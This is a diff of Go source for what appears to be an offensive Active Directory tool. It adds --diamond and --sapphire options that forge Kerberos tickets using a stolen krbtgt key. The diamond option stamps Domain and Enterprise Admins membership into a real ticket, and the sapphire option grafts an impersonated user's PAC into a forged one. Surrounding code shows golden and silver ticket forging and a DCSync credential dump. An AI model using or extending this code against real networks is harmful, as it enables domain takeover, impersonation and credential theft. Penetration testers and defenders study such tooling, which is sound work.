@@ -80,6 +80,8 @@ var (
 	ldapImpersonate string
 	ldapGolden      bool
 	ldapSilver      string
+	ldapDiamond     bool
+	ldapSapphire    bool
 	ldapForgeKey    string
 	ldapForgeSID    string
 	ldapForgeRID    uint32
@@ -1040,6 +1042,33 @@ func runLDAP(cmd *cobra.Command, args []string) {
 			}
 		}
 
+		if ldapDiamond {
+			res, err := ldapkrb.ForgeDiamond(ldapDomain, job.Target, job.Cred.Username, job.Cred.Password, job.Cred.Hash, ldapForgeKey, ldapForgeRID, []uint32{512, 519}, forgeOutBase())
+			if err != nil {
+				out.Failure(fmt.Sprintf("[Diamond] %s", err.Error()))
+			} else {
+				out.Section("Diamond Ticket", 1)
+				out.TreeEntryColored(job.Cred.Username+" (+Domain/Enterprise Admins)", core.ColorRed, false)
+				out.TreeDetail("kirbi", res.KirbiPath, res.CCachePath == "")
+				if res.CCachePath != "" {
+					out.TreeDetail("ccache", res.CCachePath, true)
+				}
+			}
+		}
+		if ldapSapphire {
+			res, err := ldapkrb.ForgeSapphire(ldapDomain, job.Target, job.Cred.Username, job.Cred.Password, job.Cred.Hash, ldapForgeKey, ldapImpersonate, ldapForgeEType, forgeOutBase())
+			if err != nil {
+				out.Failure(fmt.Sprintf("[Sapphire] %s", err.Error()))
+			} else {
+				out.Section("Sapphire Ticket", 1)
+				out.TreeEntryColored(ldapImpersonate, core.ColorRed, false)
+				out.TreeDetail("kirbi", res.KirbiPath, res.CCachePath == "")
+				if res.CCachePath != "" {
+					out.TreeDetail("ccache", res.CCachePath, true)
+				}
+			}
+		}
+
 		if doDCSync {
 			secrets, err := ldapcreds.DCSync(job.Target, ldapDomain, job.Cred.Username, job.Cred.Password, job.Cred.Hash, ldapDCSync)
 			if err != nil {
@@ -1139,12 +1168,14 @@ func init() {
 
 	ldapCmd.Flags().BoolVar(&ldapGolden, "golden", false, "Forge a golden ticket (needs --forge-key = krbtgt key); exports ccache/kirbi")
 	ldapCmd.Flags().StringVar(&ldapSilver, "silver", "", "Forge a silver ticket for this SPN (needs --forge-key = service account key); exports ccache/kirbi")
+	ldapCmd.Flags().BoolVar(&ldapDiamond, "diamond", false, "Forge a diamond ticket: get a real TGT (-u/-p or -H) then re-stamp its PAC with --forge-key (krbtgt key), adding Domain/Enterprise Admins")
+	ldapCmd.Flags().BoolVar(&ldapSapphire, "sapphire", false, "Forge a sapphire ticket: graft --impersonate's real PAC (S4U2Self+U2U) into a TGT signed with --forge-key (krbtgt key)")
 	ldapCmd.Flags().StringVar(&ldapForgeKey, "forge-key", "", "Signing key (hex): krbtgt key for --golden, service account key for --silver (NT hash = RC4, or AES128/256)")
 	ldapCmd.Flags().StringVar(&ldapForgeSID, "forge-sid", "", "Domain SID for forged tickets (auto-resolved from the domain when omitted)")
 	ldapCmd.Flags().Uint32Var(&ldapForgeRID, "forge-rid", 500, "RID of the impersonated account in forged tickets")
 	ldapCmd.Flags().IntVar(&ldapForgeEType, "forge-key-etype", 0, "Encryption type of --forge-key (0=auto: 16B->RC4, 32B->AES256; use 17 for AES128)")
 	ldapCmd.Flags().StringVar(&ldapOutBase, "out", "", "Base filename for exported tickets (default: the impersonated account name)")
-	for _, f := range []string{"golden", "silver", "forge-key", "forge-sid", "forge-rid", "forge-key-etype", "out"} {
+	for _, f := range []string{"golden", "silver", "diamond", "sapphire", "forge-key", "forge-sid", "forge-rid", "forge-key-etype", "out"} {
 		ldapCmd.Flags().SetAnnotation(f, "group", []string{"Ticket Forging"})
 	}
 
